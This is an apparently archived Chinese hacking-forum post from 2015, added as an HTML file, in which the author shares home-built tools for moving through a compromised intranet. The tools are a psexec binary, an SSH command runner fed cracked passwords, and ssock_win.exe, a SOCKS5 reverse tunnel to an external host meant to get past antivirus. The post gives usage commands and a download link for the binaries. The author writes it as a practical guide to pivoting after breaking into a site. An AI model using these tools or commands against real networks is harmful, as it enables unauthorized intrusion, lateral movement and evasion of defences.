@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>内网渗透几个小工具</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>内网渗透几个小工具</h1>
+
+<div class="meta">
+
+作者：wilson
+
+<br>
+
+发布时间：2015-04-04 17:56:08
+
+<br>
+
+浏览：19738
+
+&nbsp;&nbsp;
+
+评论：54
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">内网渗透几个小工具</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-04-04 17:56:08</span>
+<span class="meta_comments"><a href="articles-29616.html#comments">54</a></span>
+                        <span class="meta_author"><a href="members-profile-6905.html" title="wilson" rel="author" class="article-meta-data"><i class="fa fa-user"></i>wilson</a></span>
+                        <span class="meta_eyes">19738</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">好久没有发帖了，出来冒泡~<br>
+++++++++++++++++++++++++++++++++++++++++++++++++++++++++++<br>
+<strong>一)前言</strong><br>
+昨天搞站，shell是windows的administrator权限，但是反弹不出来。<font color="Red">所有东西全在命令行上面玩。</font><br>
+凤凰扫描器扫除几个smb和ssh的口令<br>
+++++++++++++++++++++++++++++++++++++++++++++++++++++++++++<br>
+<font face="仿宋_GB2312 "><strong>二）小工具</strong></font><br>
+1.psexec.exe<br>
+网上传的psexec 在命令行里执行smb命令会弹框框，导致shell卡死。像这样:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1504/150404171722fdb1410776fc8d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1504/150404171722fdb1410776fc8d.png" class="size-full visible animated" width="480px"></a></div><br>
+找到psexec.py 用pyinstaller转换为二进制文件:<br>
+usage:psexec.exe username:password@IP cmd<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1504/1504041718c3ee58ff5f55f29d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1504/1504041718c3ee58ff5f55f29d.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+linux版本psexec等等也进行分享<br>
+<br>
+<br>
+-------------------------------------------------------------------------------------------------------<br>
+2.ssh_cmd.exe<br>
+自己用python写的,pyinstaller转换二进制文件:<br>
+usage: ssh_cmd.exe [-h] --ip IP --user USERNAME --pass PASSWORD [--port PORT]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; [--cmd CMD]<br>
+<br>
+ssh commands author: wilson<br>
+<br>
+optional arguments:<br>
+&nbsp;&nbsp;-h, --help&nbsp; &nbsp;&nbsp; &nbsp; show this help message and exit<br>
+&nbsp;&nbsp;--ip IP&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ip<br>
+&nbsp;&nbsp;--user USERNAME&nbsp;&nbsp;username<br>
+&nbsp;&nbsp;--pass PASSWORD&nbsp;&nbsp;password<br>
+&nbsp;&nbsp;--port PORT&nbsp; &nbsp;&nbsp; &nbsp;port<br>
+&nbsp;&nbsp;--cmd CMD&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;shell command<br>
+<br>
+<br>
+example：<br>
+ssh_cmd.exe --ip 192.168.159.1 --user root --pass 123456 --cmd "ls -al"<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1504/150404172495c6d22bbce2d74e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1504/150404172495c6d22bbce2d74e.png" class="size-full visible animated" width="480px"></a></div><br>
+--------------------------------------------------------------------------------------------<br>
+3.ssock_win.exe<br>
+ssock再linux搭建一个socks5服务，非常好用~<br>
+详情<font style="font-size: 12px">看这里</font><font style="font-size: 12px">:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.freebuf.com%2Farticles%2Fsystem%2F12182.html" target="_blank">http://www.freebuf.com/articles/system/12182.html</a></font><br>
+<br>
+但是在windows下面，没有这个工具。<br>
+相似功能的有htran，昨天就想用htran，搭建socks5进内网。但是杀软屌得不行，htran被杀的很惨。。。。。<br>
+<br>
+<br>
+<br>
+<br>
+于是乎，我将s5.py和rtcp.py拼接一起~~写成了ssocks_win.py&nbsp;&nbsp;代码有点长，直接给exe吧<br>
+usage: ssock_win.exe [-h] --lport LPORT --rhost RHOST --rport RPORT<br>
+<br>
+just like ssock<br>
+<br>
+optional arguments:<br>
+&nbsp;&nbsp;-h, --help&nbsp; &nbsp;&nbsp;&nbsp;show this help message and exit<br>
+&nbsp;&nbsp;--lport LPORT&nbsp;&nbsp;build socket5 in this port<br>
+&nbsp;&nbsp;--rhost RHOST&nbsp;&nbsp;connect this ip<br>
+&nbsp;&nbsp;--rport RPORT&nbsp;&nbsp;connect this port<br>
+<br>
+<br>
+--lport是本地开启socks5的端口<br>
+--rhost是有外网ip的服务器的地址<br>
+--rport是<font style="font-size: 12px">外网ip的服务器的端口</font><br>
+<br>
+<br>
+外网服务器可以用lcx -listen port1 port2 来接受，也可以用rtcp.py来监听。他们是一样<br>
+<br>
+examp:<br>
+外网服务器:<br>
+lcx -listen port1 port2<br>
+<br>
+内网服务器<br>
+ssock_win.exe --lport 10100 --rhost IP --rpo<font style="font-size: 12px">rt </font><font style="font-size: 12px">port1</font><br>
+<br>
+<br>
+<font style="font-size: 12px"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1504/1504041745fb5b26c5dd3cd987.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1504/1504041745fb5b26c5dd3cd987.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<br>
+<font style="font-size: 12px">然后你用proxychains或者proxifer 连接IP and port2</font><br>
+<br>
+----------------------------------------------------------------------------------------------<br>
+<strong>三)结语</strong><br>
+文件看这里:<br>
+<font color="#ff0000"><strong>链接：<a href="https://pan.baidu.com/s/1qWLqC24" target="_blank">http://pan.baidu.com/s/1qWLqC24</a> 密码：jyur</strong></font><br>
+1.路径带中文会报错的<br>
+2.因为是pyinstaller生成，文件都比较大<br>
+3.ssock_win.exe 发包不能太频繁，但是3389还是连的起来的~ 出错以后要重新运行</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/69/05_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6905.html"><span>wilson</span></a><span class="posts">9篇文章</span><span class="posts">96篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">西电学渣</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
